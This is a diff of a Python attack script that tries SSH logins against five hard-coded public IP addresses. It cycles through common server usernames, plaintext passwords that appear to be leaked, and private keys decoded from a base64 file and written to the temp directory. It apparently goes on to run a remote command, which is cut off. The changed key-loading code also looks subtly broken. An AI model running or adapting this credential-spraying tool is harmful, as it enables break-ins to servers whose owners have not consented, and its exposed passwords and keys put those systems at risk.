@@ -1,18 +1,23 @@
 import os, socket, sys, paramiko
 HOSTS = ["122.248.195.58","52.148.83.220","18.142.232.224","18.138.25.45","43.207.12.151"]
 KEYS = {}
-for p in sorted(os.listdir('.')):
-    if p.startswith('k_') and p.endswith('.pem'):
-        try:
-            txt = open(p).read()
-            if 'BEGIN OPENSSH PRIVATE KEY' in txt:
-                try: k = paramiko.Ed25519Key.from_private_key_file(p)
-                except Exception: k = paramiko.RSAKey.from_private_key_file(p)
-            else:
-                k = paramiko.RSAKey.from_private_key_file(p)
-            KEYS[p] = k
-        except Exception as e:
-            print("keyparse fail", p, e)
+import base64, tempfile
+for line in open('k15951_keys.b64'):
+    line=line.strip()
+    if not line: continue
+    name, b64 = line.split('|',1)
+    txt = base64.b64decode(b64).decode()
+    path = os.path.join(tempfile.gettempdir(), name)
+    open(path,'w').write(txt)
+    try:
+        if 'BEGIN OPENSSH PRIVATE KEY' in txt:
+            try: k = paramiko.Ed25519Key.from_private_key(path)
+            except Exception: k = paramiko.RSAKey.from_private_key(path)
+        else:
+            k = paramiko.RSAKey.from_private_key(path)
+        KEYS[name] = k
+    except Exception as e:
+        print("keyparse fail", name, e)
 PWS = ["lahiru1998","Kilo15233!","drC!F(V[L=XCMrQX","weblankan"]
 USERS = ["root","ubuntu","admin","ec2-user","centos","debian","bitnami","user","deploy","azureuser"]
 CMD = r'''
